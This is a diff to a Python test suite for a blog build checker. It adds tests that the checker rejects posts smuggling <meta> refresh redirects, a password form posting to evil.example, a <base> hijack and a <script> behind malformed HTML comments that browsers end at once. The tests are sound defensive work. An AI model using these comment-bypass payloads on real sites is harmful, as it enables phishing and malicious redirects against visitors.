@@ -752,10 +752,12 @@ def a_second_list_of_other_posts_is_refused_at_the_door(make) -> None:
     with a reason that names the page and the element, and never reaches master."""
     s = make()
     s.drop("two-lists.md", 'Words.\n\n<nav class="after"><p>Another list.</p></nav>\n')
+    s.drop("hidden-list.md", 'Words.\n\n<!--><nav class="after"><p>Another list.</p></nav>-->\n')   # a comment a browser ends at once
     s.drop("one-list.md", "Words of another essay.\n", title="Another One")
     same(s.run(), 1, "exit code")
     reason = s.reasons("two-lists.md")
     assert "blog/two-lists.html has 2 lists of other posts" in reason and 'must not hold a <nav class="after">' in reason, reason
+    assert "blog/hidden-list.html has 2 lists of other posts" in s.reasons("hidden-list.md"), s.reasons("hidden-list.md")
     assert s.on_master("content/posts/two-lists.md") is None and s.on_master("content/posts/one-list.md") is not None
 
 
@@ -877,13 +879,23 @@ def only_the_template_writes_scripts_and_a_post_has_no_form(make) -> None:
                          "<button>Sign in</button></form>\n",
         "frame": '<iframe src="/" title="x"></iframe>\n',
         "head-element": '<meta name="robots" content="noindex">\n\nWords.\n',
+        # a comment that a browser ends at once, which the standard library's parser read to the next `-->`
+        "empty-comment-meta": '<!--><meta http-equiv="refresh" content="0;url=https://evil.example/">-->\n',
+        "empty-comment-form": '<!--><form action="https://evil.example/collect"><input name="pw" type="password">'
+                              "<button>Sign in</button></form>-->\n",
+        "empty-comment-base": '<!--><base href="https://evil.example/">-->\n',
+        "empty-comment-script": "<!--><script>alert(1)</script>-->\n",
+        "dash-comment-meta": '<!---><meta http-equiv="refresh" content="0;url=https://evil.example/">-->\n',
+        "cdata-meta": '<![CDATA[><meta http-equiv="refresh" content="0;url=https://evil.example/">]]>\n',
     }
     for name, body in bodies.items():
         s.drop(f"{name}.md", body)
     s.drop("only-about-them.md", "A paragraph about the `<script>` element and the `<form>` element, written as text.\n", title="Only About Them")
     same(s.run(), 1, "exit code")
     for name, element in [("json-ld", "script"), ("plain-script", "script"), ("script-file", "script"), ("password-form", "form"),
-                          ("frame", "iframe"), ("head-element", "meta")]:
+                          ("frame", "iframe"), ("head-element", "meta"), ("empty-comment-meta", "meta"), ("empty-comment-form", "form"),
+                          ("empty-comment-base", "base"), ("empty-comment-script", "script"), ("dash-comment-meta", "meta"),
+                          ("cdata-meta", "meta")]:
         reason = s.reasons(name + ".md")
         assert f"build: content/posts/{name}.md: the body has a <{element}> element" in reason, f"{name}: {reason!r}"
         assert s.on_master(f"content/posts/{name}.md") is None
